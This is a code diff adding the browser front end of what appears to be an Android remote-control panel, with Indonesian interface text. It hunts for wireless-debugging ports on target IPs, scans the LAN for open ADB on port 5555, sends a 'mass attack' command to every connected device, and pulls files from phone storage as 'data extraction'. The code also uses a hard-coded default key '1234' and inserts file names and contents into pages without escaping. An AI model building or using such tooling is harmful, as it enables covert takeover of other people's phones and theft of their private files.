+            appendOutput(`[HUNT] Mencari port Wireless Debugging untuk ${targetIp}...`, 'cmd-text');
+            appendOutput(`[HUNT] Scanning extreme range 30000-65000 (Mohon tunggu)...`, 'cmd-text');
+
+            try {
+                const res = await fetch(`${API_BASE}/deep-scan-ip`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ ip: targetIp })
+                });
+                const d = await res.json();
+
+                if (d.success) {
+                    appendOutput(`[HUNT] ✅ PORT DITEMUKAN: ${d.port}!`, 'success');
+                    appendOutput(`[HUNT] ${d.output}`, 'success');
+                    inputEl.value = `${targetIp}:${d.port}`;
+                } else {
+                    appendOutput(`[HUNT] ❌ PORT TIDAK DITEMUKAN. Pastikan Wireless Debugging ON di HP.`, 'error');
+                }
+            } catch (e) {
+                appendOutput('[HUNT] Server error atau offline.', 'error');
+            }
+
+            btn.innerText = '🔥 HUNT PORT';
+            btn.disabled = false;
+        }
+
+        async function scanLanNetwork() {
+            const btn = document.getElementById('scanLanBtn');
+            btn.innerText = '⏳ SCANNING LAN...';
+            btn.disabled = true;
+            appendOutput('[SCAN] Memindai seluruh jaringan lokal (LAN) untuk port 5555...', 'cmd-text');
+
+            try {
+                const res = await fetch(`${API_BASE}/scan-lan`);
+                const d = await res.json();
+
+                if (d.count === 0) {
+                    appendOutput('[SCAN] Tidak ada perangkat ADB yang aktif di LAN ini.', 'error');
+                } else {
+                    appendOutput(`[SCAN] ✅ Ditemukan ${d.count} perangkat di LAN!`, 'success');
+                    d.devices.forEach((dev, i) => {
+                        const term = document.getElementById('terminal');
+                        const div = document.createElement('div');
+                        div.className = 'line';
+                        div.style.cssText = 'cursor:pointer; padding:3px 6px; margin:2px 0; border:1px solid rgba(0,255,65,0.3); border-radius: 2px; background: rgba(0,255,65,0.05);';
+                        div.innerHTML = `<span style="color:#00ff41;">[LAN #${i + 1}]</span> <span style="color:#5bff6e; font-weight:bold;">${dev.model}</span> → <span style="color:#00ff41;">${dev.address}</span>`;
+
+                        div.onclick = () => {
+                            document.getElementById('cmdInput').value = dev.address;
+                            appendOutput(`[AUTO-FILL] IP LAN ${dev.address} (${dev.model}) terpilih.`, 'success');
+                        };
+                        term.appendChild(div);
+                    });
+                }
+            } catch (e) {
+                appendOutput('[SCAN] Server error atau offline.', 'error');
+            }
+
+            btn.innerText = '🌐 SCAN LAN';
+            btn.disabled = false;
+        }
+
+        document.getElementById('execBtn').onclick = () => {
+            const inp = document.getElementById('cmdInput');
+            runCommand(inp.value.trim());
+            inp.value = "";
+        };
+
+        document.onkeydown = (e) => { if (e.key === "Enter") document.getElementById('execBtn').click(); };
+
+        // ===== TAILSCALE INTEGRATION =====
+        let tsOpen = false;
+
+        function toggleTsPanel() {
+            tsOpen = !tsOpen;
+            document.getElementById('tsOverlay').classList.toggle('open', tsOpen);
+            if (tsOpen) fetchTailscale();
+        }
+
+        // Close ts panel when clicking outside
+        document.addEventListener('click', (e) => {
+            const overlay = document.getElementById('tsOverlay');
+            const pill = document.getElementById('tsPill');
+            if (tsOpen && !overlay.contains(e.target) && !pill.contains(e.target)) {
+                tsOpen = false;
+                overlay.classList.remove('open');
+            }
+        });
+
+        async function fetchTailscale() {
+            try {
+                const res = await fetch(`${API_BASE}/tailscale-status`);
+                const d = await res.json();
+
+                if (!d.installed) {
+                    document.getElementById('tsText').innerText = 'TS: OFFLINE';
+                    document.getElementById('tsMyIpVal').innerText = 'Not found';
+                    document.getElementById('tsPeerList').innerHTML = '<div style="font-size:0.65rem;color:#554;">Tailscale CLI tidak ditemukan. Pastikan sudah login.</div>';
+                    return;
+                }
+
+                // Update pill
+                const pill = document.getElementById('tsPill');
+                pill.classList.add('active');
+                document.getElementById('tsText').innerText = `TS: ${d.my_ip}`;
+                document.getElementById('tsMyIpVal').innerText = d.my_ip;
+                document.getElementById('tsPeerCount').innerText = d.peers.filter(p => p.active).length + ' / ' + d.peer_count;
+
+                // Render peers
+                const list = document.getElementById('tsPeerList');
+                if (d.peers.length === 0) {
+                    list.innerHTML = '<div style="font-size:0.65rem;color:#334;">Belum ada peer terhubung. Instal Tailscale di HP.</div>';
+                    return;
+                }
+                list.innerHTML = '';
+                d.peers.forEach(peer => {
+                    const el = document.createElement('div');
+                    el.className = 'ts-peer';
+                    el.innerHTML = `
+    <div>
+        <div class="ph">${peer.hostname}</div>
+        <div class="pip">${peer.ip}</div>
+    </div>
+    <div style="display:flex;gap:6px;align-items:center;">
+        <span class="status ${peer.active ? 'on' : 'off'}">${peer.active ? 'ONLINE' : 'OFFLINE'}</span>
+        ${peer.active ? `<button class="ts-connect-btn" onclick="tsConnect('${peer.ip}')">ADB LINK</button>` : ''}
+    </div>`;
+                    list.appendChild(el);
+                });
+
+            } catch (e) {
+                document.getElementById('tsPeerList').innerHTML = '<div style="font-size:0.65rem;color:#f44;">⚠ Server offline. Jalankan bat.bat.</div>';
+            }
+        }
+
+
+
+        function tsConnect(ip) {
+            reconnectDevice(ip);
+            tsOpen = false;
+            document.getElementById('tsOverlay').classList.remove('open');
+        }
+
+        // Auto-fetch Tailscale status every 30s
+        setInterval(fetchTailscale, 30000);
+        setTimeout(fetchTailscale, 2000); // Initial load after 2s
+
+        async function handleMassCommand() {
+            const targetCid = prompt("[ MASS DISPATCH ]\nMasukkan CID yang ingin disebar (Contoh: 66, 9, atau 103):", "");
+            if (!targetCid) return;
+
+            const listRes = await fetch(`${API_BASE}/execute`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ cmd: 1, key: sessionStorage.getItem('phantom_key') || "1234" })
+            });
+            const listData = await listRes.json();
+            const lines = listData.output.split('\n');
+            const serials = [];
+            lines.forEach(l => { if (l.includes('\tdevice')) serials.push(l.split('\t')[0]); });
+
+            if (serials.length === 0) {
+                appendOutput("⚠️ TIDAK ADA ARMADA AKTIF UNTUK SERANGAN MASAL.", "error");
+                return;
+            }
+
+            appendOutput(`📡 MEMULAI SERANGAN MASAL (#${targetCid}) PADA ${serials.length} PERANGKAT...`, "success");
+
+            for (const sn of serials) {
+                appendOutput(`➤ DISPATCHING TO: ${sn}...`, "cmd-text");
+                // Run command for each serial
+                const res = await fetch(`${API_BASE}/execute`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ cmd: parseInt(targetCid), serial: sn, key: sessionStorage.getItem('phantom_key') || "1234" })
+                });
+                const d = await res.json();
+                appendOutput(`[${sn}] ${d.output}`, d.output.includes('❌') ? 'error' : 'success');
+            }
+            appendOutput("✅ OPERASI SELESAI.", "success");
+        }
+
+        let explorerCwd = "/sdcard/";
+
+        async function previewFile(name) {
+            const modal = document.getElementById('previewModal');
+            const content = document.getElementById('previewContent');
+            content.innerHTML = `
+    <div style="display:flex; flex-direction:column; align-items:center; gap:25px;">
+        <div
+            style="width:60px; height:60px; border:4px solid rgba(0,255,65,0.1); border-top-color:var(--matrix); border-radius:50%; animation: spin 0.8s linear infinite;">
+        </div>
+        <div style="font-family:'Share Tech Mono'; color:var(--matrix); letter-spacing:3px;">EXTRACTING_DATA: ${name}...
+        </div>
+    </div>
+    `;
+            modal.style.display = "flex";
+
+            const fullPath = (explorerCwd.endsWith('/') ? explorerCwd : explorerCwd + '/') + name;
+            appendOutput(`[INTEL] Extracting ${name} from payload zone...`, 'cmd-text');
+
+            try {
+                const res = await fetch(`${API_BASE}/execute`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        cmd: 23,
+                        text: fullPath, // Mengirimkan path lengkap ke device
+                        serial: window.SKP_SERIAL || "", // Gunakan identitas serial aslinya
+                        key: sessionStorage.getItem('skp_key') || "1234"
+                    })
+                });
+                const d = await res.json();
+
+                if (d.output && d.output.includes('pulled')) {
+                    content.innerHTML = "";
+                    const ext = name.split('.').pop().toLowerCase();
+                    const fileUrl = `${API_BASE}/${encodeURIComponent(name)}`;
+
+                    if (['png', 'jpg', 'jpeg', 'gif', 'webp'].includes(ext)) {
+                        content.innerHTML = `<img src="${fileUrl}"
+        style="max-width:100%; max-height:80vh; border:1px solid var(--matrix); box-shadow:0 0 25px rgba(0,255,65,0.3);">`;
+                    } else if (['mp4', 'mkv', 'avi', 'mov', 'webm'].includes(ext)) {
+                        content.innerHTML = `<video src="${fileUrl}" controls autoplay
+        style="max-width:100%; max-height:80vh; border:1px solid var(--matrix);"></video>`;
+                    } else {
+                        const txtRes = await fetch(fileUrl);
+                        const txt = await txtRes.text();
+                        content.innerHTML = `
+    <pre
+        style="color:var(--matrix); text-align:left; background:rgba(0,10,0,0.8); padding:15px; border:1px solid var(--border); overflow:auto; max-height:70vh; width:100%; font-size:0.8rem;">${txt}</pre>
+    `;
+                    }
+                } else {
+                    modal.style.display = "none";
+                    appendOutput("[ERR] DATA EXTRACTION FAILED: " + d.output, "error");
+                }
+            } catch (e) {
+                modal.style.display = "none";
+                appendOutput("[ERR] CONNECTION TIMEOUT DURING EXTRACTION", "error");
+            }
+        }
+
+        function openExplorer(raw) {
+            if (raw.includes('ls: ') || raw.includes('No such')) {
+                appendOutput(`[EXPLORER] Error: Folder cannot be accessed.`, "error");
+                // Reset to sdcard if lost
+                explorerCwd = "/sdcard/";
+                return;
+            }
+            const grid = document.getElementById('explorerGrid');
+            const overlay = document.getElementById('explorer');
+            grid.innerHTML = "";
+            overlay.style.display = "flex";
+
+            // Breadcrumb UI
+            const bc = document.createElement('div');
+            bc.style.cssText = "grid-column: 1/-1; padding:10px; border-bottom:1px solid var(--border); margin-bottom:15px; font-size: 0.7rem; color: var(--matrix-dim);";
+            bc.innerHTML = `📍 CURRENT LOCATION: <span style="color:var(--matrix);">${explorerCwd}</span>`;
+            grid.appendChild(bc);
+
+            // Back button
+            if (explorerCwd !== "/sdcard/") {
+                const back = document.createElement('div');
+                back.className = "file-item folder";
+                back.innerHTML = `<div class="file-icon">⬅️</div>
+    <div class="file-name">.. [BACK]</div>`;
+                back.onclick = () => {
+                    const parts = explorerCwd.split('/').filter(x => x);
+                    parts.pop();
+                    explorerCwd = "/" + parts.join('/') + (parts.length > 0 ? "/" : "");
+                    if (explorerCwd === "/" || explorerCwd === "") explorerCwd = "/sdcard/";
+                    runCommand(24, true, explorerCwd);
+                };
+                grid.appendChild(back);
+            }
+
+            const lines = raw.split('\n');
+            lines.forEach(line => {
+                const l = line.trim();
+                if (!l || l.includes('total ')) return;
+                const isDir = l.endsWith('/') || l.endsWith('@');
+                const name = l.replace(/[\/*@]$/, "");
+
+                const item = document.createElement('div');
+                item.className = `file-item ${isDir ? 'folder' : ''}`;
+
+                let emoji = isDir ? "📁" : "📄";
+                const ext = name.split('.').pop().toLowerCase();
+                if (!isDir) {
+                    if (['png', 'jpg', 'jpeg', 'gif'].includes(ext)) emoji = "🖼️";
+                    else if (['mp4', 'mkv', 'avi', 'mov'].includes(ext)) emoji = "🎬";
+                    else if (['apk'].includes(ext)) emoji = "📦";
+                }
+
+                item.innerHTML = `
+    <div class="file-icon">${emoji}</div>
+    <div class="file-name">${name}</div>
+    `;
+
+                item.onclick = () => {
+                    if (isDir) {
+                        const cleanName = name.trim();
+                        const parts = explorerCwd.split('/').filter(x => x);
+                        parts.push(cleanName);
+                        explorerCwd = "/" + parts.join('/') + "/";
+                        runCommand(24, true, explorerCwd);
+                    } else {
+                        previewFile(name);
+                    }
+                };
+                grid.appendChild(item);
+            });
+        }
+
+        function closePreview() {
+            document.getElementById('previewModal').style.display = "none";
+            document.getElementById('previewContent').innerHTML = "";
+        }
+
+        function closeExplorer() {
+            document.getElementById('explorer').style.display = "none";
+        }
+    </script>
+</body>
+
+</html>
